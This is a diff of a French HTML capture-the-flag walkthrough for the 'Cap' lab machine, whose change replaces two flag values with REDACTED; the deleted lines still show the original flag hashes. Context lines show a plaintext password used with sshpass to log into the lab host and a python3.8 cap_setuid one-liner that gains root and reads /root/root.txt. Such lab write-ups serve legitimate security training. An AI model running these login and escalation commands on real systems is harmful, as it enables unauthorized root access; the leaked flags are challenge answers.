@@ -64,7 +64,7 @@ strings cap0.pcap | grep -iE &#x27;USER|PASS&#x27;</pre>
 <p>Les identifiants passent en SSH (ils passent aussi en FTP — même compte local). user.txt est dans le home, sans détour.</p>
 <pre class="cmd" data-cmd="sshpass -p &#x27;Buck3tH4TF0RM3!&#x27; ssh nathan@10.129.156.253 &#x27;cat ~/user.txt&#x27;">sshpass -p &#x27;Buck3tH4TF0RM3!&#x27; ssh nathan@10.129.156.253 &#x27;cat ~/user.txt&#x27;</pre>
 <figure><img src="/assets/shots/cap/04-user.png" alt="Première preuve de possession." loading="lazy"><figcaption>Première preuve de possession.</figcaption></figure>
-<div class="flagbox"><div class="lab">FLAG</div><div class="val">ee255326af06a65ed4cc7b2088aa983a</div></div>
+<div class="flagbox"><div class="lab">FLAG</div><div class="val">REDACTED</div></div>
 </section><section id="privesc" class="reveal">
 <h2><span class="idx">05</span>La box s&#x27;appelle Cap pour une raison</h2>
 <p>getcap -r / répond aussitôt : /usr/bin/python3.8 porte cap_setuid. Un interpréteur avec cap_setuid, c&#x27;est un shell root avec des étapes en plus — une ligne, pas de compilateur, pas de gymnastique GTFOBins au-delà du classique os.setuid(0).</p>
@@ -72,7 +72,7 @@ strings cap0.pcap | grep -iE &#x27;USER|PASS&#x27;</pre>
 /usr/bin/python3.8 -c &#x27;import os; os.setuid(0); os.system(&quot;cat /root/root.txt&quot;)&#x27;">getcap -r / 2&gt;/dev/null
 /usr/bin/python3.8 -c &#x27;import os; os.setuid(0); os.system(&quot;cat /root/root.txt&quot;)&#x27;</pre>
 <div class="figflow"><figure><img src="/assets/shots/cap/05-getcap.png" alt="À gauche : la liste des capabilities. À droite : le one-liner et la seconde preuve." loading="lazy"><figcaption>À gauche : la liste des capabilities. À droite : le one-liner et la seconde preuve.</figcaption></figure><figure><img src="/assets/shots/cap/06-root.png" alt="À gauche : la liste des capabilities. À droite : le one-liner et la seconde preuve." loading="lazy"><figcaption>À gauche : la liste des capabilities. À droite : le one-liner et la seconde preuve.</figcaption></figure></div>
-<div class="flagbox"><div class="lab">FLAG</div><div class="val">3a56b3519a82e75172d1010a24be5561</div></div>
+<div class="flagbox"><div class="lab">FLAG</div><div class="val">REDACTED</div></div>
 <div class="box warn"><div class="bt">Lire le nom de la box</div><p>Quand la machine s&#x27;appelle Cap et que la privesc est une capability, l&#x27;indice était dans le titre. sudo -l était une impasse — la box n&#x27;a jamais prévu sudo.</p></div>
 </section><section id="wrap" class="reveal">
 <h2><span class="idx">06</span>Boucler la boucle</h2>
